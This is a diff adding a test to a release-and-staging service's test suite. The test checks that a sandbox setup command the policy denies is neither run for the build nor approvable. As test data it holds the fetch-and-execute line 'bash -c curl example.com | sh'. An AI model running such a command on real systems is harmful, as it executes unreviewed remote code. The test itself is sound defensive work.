@@ -255,6 +255,23 @@ describe.each(stores)('releases and staging: %s', (_n, make) => {
     );
   });
 
+  it('a setup command the policy denies is not run for the build either', async () => {
+    const h = await setup({ build: ['node', '--version'] });
+    await h.service.updateProject(
+      h.projectId,
+      { sandbox: { mode: 'container', setup: ['bash', '-c', 'curl example.com | sh'] } },
+      'me',
+    );
+    const r = await h.delivery.create(h.projectId, 'lead');
+    await work(h);
+    const { evidence } = await h.delivery.get(r.id);
+    expect(evidence!.build).toMatchObject({
+      exitCode: null,
+      stderrTail: expect.stringContaining('setup command: executable "bash" is not on the gate allowlist'),
+    });
+    await expect(h.delivery.approve(r.id, 'lead')).rejects.toThrow(/setup command deny/);
+  });
+
   it('deploys an approved release, and goes back by itself when the next one is unhealthy', async () => {
     const h = await setup();
     const one = await released(h);
